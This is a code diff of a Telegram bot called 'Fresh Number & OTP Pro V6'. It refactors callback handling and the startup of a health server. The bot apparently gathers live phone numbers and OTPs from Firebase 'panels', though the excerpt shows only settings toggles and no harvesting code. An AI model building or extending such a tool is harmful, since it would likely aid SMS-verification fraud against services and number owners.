-        bot.answer_callback_query(call.id)
-        send_bulk_campaigns_history(chat_id, msg_id)
-        return
-
     # ── Panels & Settings ──
     if data == "settings_menu":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
     if data == "add_panel":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         set_state(user_id, step="add_panel")
         safe_send_message(chat_id, "📝 <b>Send Firebase URLs or .txt/.json file:</b>", parse_mode="HTML")
         return
 
     if data == "view_panels":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         send_panels_list_message(chat_id, msg_id)
         return
 
@@ -3928,12 +2861,12 @@ def handle_callback(call):
             STATS["locked_panels"] = 0
         save_store()
         _sync_panels_txt_file()
-        bot.answer_callback_query(call.id, f"🧹 Removed {removed} locked panels!")
+        safe_answer_callback(call, f"🧹 Removed {removed} locked panels!")
         send_panels_list_message(chat_id, msg_id)
         return
 
     if data == "clear_panels_prompt":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("⚠️ Yes, Clear All", "clear_panels_action", "danger"), ib("❌ Cancel", "view_panels", "primary"))
         safe_edit_or_send(chat_id, msg_id, "⚠️ <b>Delete ALL panels?</b>", reply_markup=kb)
@@ -3949,21 +2882,21 @@ def handle_callback(call):
             STATS["total_live_numbers"] = 0
         save_store()
         _sync_panels_txt_file()
-        bot.answer_callback_query(call.id, "🗑 Panels cleared!")
+        safe_answer_callback(call, "🗑 Panels cleared!")
         send_dashboard(chat_id, msg_id)
         return
 
     if data == "clear_used":
         clear_used_numbers_db()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, f"🗑 Used cleared! {STATS['total_live_numbers']} Live ready")
+        safe_answer_callback(call, f"🗑 Used cleared! {STATS['total_live_numbers']} Live ready")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
     if data == "toggle_auto_stream":
         STORE["auto_stream"] = not STORE.get("auto_stream", False)
         save_store()
-        bot.answer_callback_query(call.id, f"🔥 Auto-Stream: {'ON' if STORE['auto_stream'] else 'OFF'}")
+        safe_answer_callback(call, f"🔥 Auto-Stream: {'ON' if STORE['auto_stream'] else 'OFF'}")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
@@ -3972,7 +2905,7 @@ def handle_callback(call):
         cur = int(STORE.get("stream_timeout_min", 15))
         STORE["stream_timeout_min"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 15
         save_store()
-        bot.answer_callback_query(call.id, f"⏱ Expire: {STORE['stream_timeout_min']}m")
+        safe_answer_callback(call, f"⏱ Expire: {STORE['stream_timeout_min']}m")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
@@ -3982,7 +2915,7 @@ def handle_callback(call):
         STORE["prewarm_target"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 25
         save_store()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, f"⚡ Buffer: {STORE['prewarm_target']}")
+        safe_answer_callback(call, f"⚡ Buffer: {STORE['prewarm_target']}")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
@@ -3991,25 +2924,25 @@ def handle_callback(call):
         cur = STORE.get("concurrency", 120)
         STORE["concurrency"] = choices[(choices.index(cur) + 1) % len(choices)] if cur in choices else 120
         save_store()
-        bot.answer_callback_query(call.id, f"🚀 Concurrency: {STORE['concurrency']}")
+        safe_answer_callback(call, f"🚀 Concurrency: {STORE['concurrency']}")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
     if data == "toggle_multi_stream":
         STORE["multi_stream"] = not STORE.get("multi_stream", True)
         save_store()
-        bot.answer_callback_query(call.id, f"🔀 Multi-Stream: {'ON' if STORE['multi_stream'] else 'OFF'}")
+        safe_answer_callback(call, f"🔀 Multi-Stream: {'ON' if STORE['multi_stream'] else 'OFF'}")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
     if data == "toggle_auto_prewarm":
         STORE["auto_prewarm"] = not STORE.get("auto_prewarm", True)
         save_store()
-        bot.answer_callback_query(call.id, f"🔁 Auto Scan: {'ON' if STORE['auto_prewarm'] else 'OFF'}")
+        safe_answer_callback(call, f"🔁 Auto Scan: {'ON' if STORE['auto_prewarm'] else 'OFF'}")
         send_panels_and_settings_hub(chat_id, msg_id)
         return
 
-    bot.answer_callback_query(call.id)
+    safe_answer_callback(call)
 
 
 # ─── RENDER HEALTH WEB SERVER ────────────────────────────────────────────────
@@ -4032,8 +2965,8 @@ def start_web_server():
         allow_reuse_address = True
 
     try:
-        with ReusableTCPServer(("", port), Handler) as httpd:
-            logger.info(f"Health server running on port {port}")
+        with ReusableTCPServer(("0.0.0.0", port), Handler) as httpd:
+            logger.info(f"Health server running on 0.0.0.0:{port}")
             httpd.serve_forever()
     except Exception as e:
         logger.warning(f"Health server notice on port {port}: {e}")
@@ -4041,10 +2974,10 @@ def start_web_server():
 
 # ─── MAIN ENTRY ──────────────────────────────────────────────────────────────
 if __name__ == "__main__":
+    threading.Thread(target=start_web_server, daemon=True).start()
     init_db()
     load_store()
     start_engine_loop()
-    threading.Thread(target=start_web_server, daemon=True).start()
 
     print("🤖 Fresh Number & OTP Pro V6 start ho raha hai...")
     print(f"   Admin ID: {ADMIN_USER_ID} | Panels: {len(STORE['panels'])} | Filters: {len(STORE['custom_filters'])}")
